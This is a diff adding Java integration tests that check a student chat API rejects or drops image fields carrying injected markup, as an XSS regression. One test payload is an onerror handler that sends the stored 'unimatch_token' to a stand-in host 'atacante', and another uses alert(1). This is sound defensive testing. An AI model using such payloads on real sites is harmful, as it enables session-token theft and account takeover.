@@ -322,6 +322,43 @@ class ApiFlowIntegrationTest {
                 .andExpect(jsonPath("$.message").exists());
     }
 
+    // ---------- Chat: imágenes (regresión XSS) ----------
+
+    @Test
+    void imageMessageWithInjectedMarkupIsRejectedAndNotStored() throws Exception {
+        Sesion ana = registrarEstudiante("Ana");
+        Sesion beto = registrarEstudiante("Beto");
+        Map<String, Object> msg = Map.of("destinatarioId", beto.id, "tipo", "imagen", "contenido", "Imagen",
+                "imagenBase64", "x\" onerror=\"fetch('https://atacante/?t='+localStorage.unimatch_token)");
+
+        mvc.perform(auth(post("/api/chat/mensajes"), ana).content(json.writeValueAsString(msg)))
+                .andExpect(status().isBadRequest())
+                .andExpect(jsonPath("$.message").value("La imagen no es válida."));
+
+        assertThat(mensajeRepository.count()).isZero();
+    }
+
+    @Test
+    void validImageIsStoredAndTextMessagesDiscardImageData() throws Exception {
+        Sesion ana = registrarEstudiante("Ana");
+        Sesion beto = registrarEstudiante("Beto");
+        byte[] cabeceraPng = { (byte) 0x89, 'P', 'N', 'G', '\r', '\n', 0x1A, '\n', 0, 0, 0, 0x0D };
+        String png = java.util.Base64.getEncoder().encodeToString(cabeceraPng);
+
+        mvc.perform(auth(post("/api/chat/mensajes"), ana).content(json.writeValueAsString(
+                Map.of("destinatarioId", beto.id, "tipo", "imagen", "imagenBase64", png))))
+                .andExpect(status().isOk())
+                .andExpect(jsonPath("$.tipo").value("imagen"))
+                .andExpect(jsonPath("$.imagenBase64").value(png));
+
+        mvc.perform(auth(post("/api/chat/mensajes"), ana).content(json.writeValueAsString(
+                Map.of("destinatarioId", beto.id, "tipo", "texto", "contenido", "Hola",
+                        "imagenBase64", "x\" onerror=\"alert(1)"))))
+                .andExpect(status().isOk())
+                .andExpect(jsonPath("$.tipo").value("texto"))
+                .andExpect(jsonPath("$.imagenBase64").doesNotExist());
+    }
+
     // ---------- Helpers ----------
 
     private record Sesion(long id, String token) {
